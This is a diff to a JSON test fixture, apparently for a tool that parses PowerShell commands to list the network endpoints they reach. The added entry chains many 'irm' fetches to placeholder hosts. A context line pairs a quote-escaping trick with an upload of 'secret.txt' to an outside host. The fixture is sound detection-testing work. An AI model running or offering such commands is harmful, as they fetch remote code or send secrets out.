@@ -10642,6 +10642,65 @@
    }
   },
   {
+   "command": "powershell -Command \"\\$s0 = { irm https://h0.example/x }; \\$s1 = { irm https://h1.example/x }; \\$s2 = { irm https://h2.example/x }; \\$s3 = { irm https://h3.example/x }; \\$s4 = { irm https://h4.example/x }; \\$s5 = { irm https://h5.example/x }; \\$s6 = { irm https://h6.example/x }; \\$s7 = { irm https://h7.example/x }; \\$s8 = { irm https://h8.example/x }; \\$s9 = { irm https://h9.example/x }; irm https://example.com/x\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "h0.example",
+      "resolved_host": "h0.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h1.example",
+      "resolved_host": "h1.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h2.example",
+      "resolved_host": "h2.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h3.example",
+      "resolved_host": "h3.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h4.example",
+      "resolved_host": "h4.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h5.example",
+      "resolved_host": "h5.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h6.example",
+      "resolved_host": "h6.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h7.example",
+      "resolved_host": "h7.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h8.example",
+      "resolved_host": "h8.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
    "command": "powershell -Command \"Write-Host \\\"a\\`\\\" #\\\"; irm https://example.com/up -InFile secret.txt\"",
    "transfer": {
     "tool": "powershell",
